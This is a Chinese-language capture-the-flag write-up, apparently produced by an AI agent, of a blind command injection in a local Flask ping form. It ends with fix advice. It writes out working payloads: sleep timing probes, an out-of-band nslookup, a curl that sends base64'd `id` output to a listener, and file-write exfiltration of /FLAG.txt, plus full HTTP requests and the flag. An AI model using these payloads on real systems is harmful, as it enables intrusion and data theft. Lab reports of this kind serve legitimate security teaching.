@@ -1,0 +1,220 @@
+# Almost Blind 命令注入渗透测试报告
+
+## 1. 概述
+
+| 项目 | 内容 |
+|------|------|
+| 目标 | http://127.0.0.1:32808/ |
+| 漏洞类型 | Almost Blind Command Injection (CWE-77/CWE-78) |
+| 严重度 | Critical (远程命令执行) |
+| 最终成果 | flag{2fd3f08a-0619-40ce-8866-fd6864c3d1b8} |
+| 执行时间 | 2026-12-03 15:15 ~ 15:46 |
+
+## 2. 执行计划
+
+任务采用分层子任务树执行，整体流程为：
+
+1. **端点分析与参数定位** -> 确认注入点
+2. **时间延迟法注入确认** -> 建立命令执行证据
+3. **盲注外带通道并行验证** -> DNS / HTTP / 文件写入三通道竞争
+4. **Flag 提取** -> 利用成功通道读取目标文件
+5. **备选路径** -> 信息泄露探测（并行执行，最终未命中）
+
+## 3. 详细执行过程与结果
+
+### 3.1 端点功能分析与注入参数定位 (Task 1-1)
+
+#### 3.1.1 首页 HTML 结构分析
+
+**操作**: GET http://127.0.0.1:32808/
+
+**结果**:
+- 响应状态码: 200，响应体 423 字节
+- 服务端指纹: `Werkzeug/3.0.6 Python/3.8.20`（Flask 应用）
+- 表单结构: `<form action="/ping" method="post">`
+- 唯一输入字段: `<input type="text" name="ip_address">`
+- 无隐藏字段、无 JS/AJAX 调用
+
+**结论**: 候选注入参数名确认为 `ip_address`，提交方式 POST，Content-Type 为 `application/x-www-form-urlencoded`。
+
+#### 3.1.2 静态资源与信息泄露检查
+
+**操作**: 对 8 个路径逐一检查
+
+| 路径 | 状态码 | 结果 |
+|------|--------|------|
+| /static/ | 404 | fail |
+| /static/styles.css | 200 | 纯 CSS，无敏感信息 |
+| /static/.git/HEAD | 404 | fail |
+| /static/.env | 404 | fail |
+| /static/backup/ | 404 | fail |
+| /static/app.py | 404 | fail |
+| /static/index.js | 404 | fail |
+| /robots.txt | 404 | fail |
+
+**结论**: 不存在源码泄露、目录遍历或配置暴露。
+
+### 3.2 基于时间延迟的命令注入确认 (Task 1-2)
+
+#### 3.2.1 基线建立
+
+3 次 `ip_address=localhost` POST 请求：
+
+| 序号 | Server Time |
+|------|-------------|
+| 1 | 1.059s |
+| 2 | 1.054s |
+| 3 | 1.060s |
+
+**基线 T0 = 1.059s**（中位数），方差 < 6ms。
+
+#### 3.2.2 `;` 分隔符注入测试
+
+3 次 `ip_address=localhost; sleep 5` POST 请求：
+
+| 序号 | Server Time | 延迟量 (T1-T0) |
+|------|-------------|----------------|
+| 1 | 6.038s | 4.979s |
+| 2 | 6.047s | 4.988s |
+| 3 | 6.059s | 5.000s |
+
+**T1 = 6.047s，T1 - T0 = 4.99s >= 4.0s，判定 PASS。**
+
+#### 3.2.3 `&&` 分隔符注入测试
+
+首次使用 `post-params: localhost&&sleep 5` 时返回 400 BAD REQUEST，原因是表单编码将 `&&` 解析为参数分隔符。改用 `body` 字段传入 URL 编码值 `ip_address=localhost%26%26sleep%205` 后：
+
+| 序号 | Server Time | 延迟量 (T2-T0) |
+|------|-------------|----------------|
+| 1 | 6.053s | 4.994s |
+
+**T2 - T0 = 4.99s >= 4.0s，判定 PASS。**
+
+**触发请求示例**:
+```
+POST /ping HTTP/1.1
+Host: 127.0.0.1:32808
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 31
+
+ip_address=localhost%3B+sleep+5
+```
+
+**响应**: HTTP/1.1 200 OK，`<pre>Host is reachable!</pre>`，server time 6.038s。
+
+### 3.3 盲注外带通道验证 (Task 1-3)
+
+#### 3.3.1 DNS 带外通道
+
+**Payload**: `ip_address=localhost; nslookup oobtest.invalid-dnsx-domain-9x7k.com;`
+
+**结果**: Server time 1.048s，与基线 T0 无差异。nslookup 瞬间返回，表明目标容器无可用出站 DNS 解析能力。当前环境亦无 DNSLog 观测服务。
+
+**判定**: FAIL，DNS 外带不可用。
+
+#### 3.3.2 HTTP localhost 回连通道
+
+**操作**: 启动 `nc -lvnp 9999` 监听，发送 `localhost; curl http://127.0.0.1:9999/$(id|base64|tr -d '\n');`
+
+**结果**: nc 绑定端口失败（Address already in use），无法建立有效监听端。
+
+**判定**: FAIL，HTTP 回连通道因端口冲突无法完成验证。
+
+#### 3.3.3 文件写入 static/ 并 Web 读取通道
+
+**步骤 1 - 通道验证**:
+
+- 注入: `localhost;id > static/out2.txt;`
+- 读取: `GET http://127.0.0.1:32808/static/out2.txt`
+- 结果: 200 OK，返回 `uid=0(root) gid=0(root) groups=0(root)`
+
+注意: 绝对路径 `/static/` 不可用，仅相对路径 `static/`（相对于 Flask 工作目录 `/app`）有效。
+
+**步骤 2 - 目录枚举**:
+
+- 注入: `localhost;ls / > static/ls.txt;`
+- 读取: 返回根目录列表，发现 `FLAG.txt`
+
+同时写入 `env.txt`（无 flag 相关环境变量）、`f1.txt`（`cat /flag` 为空）、`f2.txt`（`cat /flag.txt` 为空）。
+
+**步骤 3 - Flag 提取**:
+
+- 注入: `localhost;cat /FLAG.txt > static/flag.txt;`
+- 读取: `GET http://127.0.0.1:32808/static/flag.txt`
+- 结果: HTTP/1.1 200 OK，Content-Length: 44
+
+```
+"flag{2fd3f08a-0619-40ce-8866-fd6864c3d1b8}"
+```
+
+**判定**: PASS。
+
+**完整触发请求**:
+```
+POST /ping HTTP/1.1
+Host: 127.0.0.1:32808
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 65
+
+ip_address=localhost%3Bcat%20%2FFLAG.txt%20%3E%20static%2Fflag.txt%3B
+```
+
+### 3.4 备选路径分析 (Task 1-5)
+
+**部分回显分析**: 响应体 `<pre>` 内容仅反映 ping 成功/失败的布尔信号（"Host is reachable!" / "Host is unreachable!"），注入命令的退出码不影响该输出。时间差异可作为辅助信号（localhost ~1.07s vs 无效主机 ~0.14s）。
+
+**信息泄露探测**: 对 8 个常见路径（路径穿越、/.git/config、/.env、/flag、/flag.txt、/backup.zip、/app.py、/source.txt）逐一检查，全部返回 404。
+
+**框架识别**: Flask (Werkzeug/3.0.6 Python/3.8.20)。
+
+## 4. 漏洞利用链总结
+
+```
+输入点定位 (ip_address 参数)
+    -> 注入确认 (; / && 分隔符触发 sleep 5s)
+        -> 外带通道选择 (文件写入 static/ 成功)
+            -> 目录枚举 (ls / 发现 FLAG.txt)
+                -> Flag 提取 (cat /FLAG.txt > static/flag.txt)
+```
+
+关键约束与发现:
+- 目标进程以 root 权限运行，无文件访问限制
+- Flask 工作目录为 `/app`，相对路径 `static/` 写入成功
+- DNS 出站被阻断，HTTP 回连因端口冲突未验证成功
+- "Almost blind" 体现在: 仅返回布尔信号，注入命令输出不直接回显
+
+## 5. 修复建议
+
+1. 使用 `shlex.quote()` 或 `subprocess.run()` 列表参数方式替代 `shell=True` 命令拼接
+2. 对用户输入实施严格白名单校验（仅允许合法 IP 地址或主机名字符）
+3. 以非 root 用户运行 Web 服务，限制文件系统访问权限
+4. 禁用 static/ 目录的写权限或将输出目录与 web 可访问路径隔离
+
+## 6. 最终交付
+
+| 项目 | 值 |
+|------|-----|
+| Flag | `flag{2fd3f08a-0619-40ce-8866-fd6864c3d1b8}` |
+| 注入端点 | POST http://127.0.0.1:32808/ping |
+| 注入参数 | ip_address |
+| 有效分隔符 | `;` 和 `&&` |
+| 外带通道 | 文件写入相对路径 static/ + GET /static/*.txt |
+| Flag 位置 | /FLAG.txt（根目录） |
+| 风险记录 | 已通过 cybersecurity-risk 工具落库 |
+
+## 7. 证据文件索引
+
+以下文件保存在工作区目录 `/home/djx/yakit-projects/aispace/32808_session_20261203_989de/` 下，包含完整工具调用记录与原始响应数据：
+
+| 子任务 | 文件路径 | 内容说明 |
+|--------|----------|----------|
+| 1-1-1 | task_1-1-1_homepage_html_analysis/tool_calls/1_do_http_request.md | 首页 GET 请求与完整响应 |
+| 1-1-2 | task_1-1-2_static_info_leak_check/tool_calls/ | 8 个路径检查的完整请求响应 |
+| 1-2-1 | task_1-2-1_sleep_positive_verification/tool_calls/ | 基线与注入测试全部 8 次请求记录 |
+| 1-3-1 | task_1-3-1_dns_oob_verification/tool_calls/1_do_http_request_dns_oob_timing_probe.md | DNS 外带测试请求与响应 |
+| 1-3-2 | task_1-3-2_http_callback_verification/tool_calls/ | HTTP 回连验证全过程 |
+| 1-3-3 | task_1-3-3_文件写入static并web读取提取fl/tool_calls/ | 文件写入通道验证与 flag 提取全过程 |
+| 1-3-3 | task_1-3-3_文件写入static并web读取提取fl/tool_calls/5_cybersecurity-risk.md | 风险落库记录（含完整 payload、request、response） |
+| 1-5 | task_1-5_fallback_path_analysis/tool_calls/ | 备选路径探测全部请求记录 |
+
+各子任务目录下的 `*_result_summary.txt` 包含该子任务的完整执行摘要与结论。
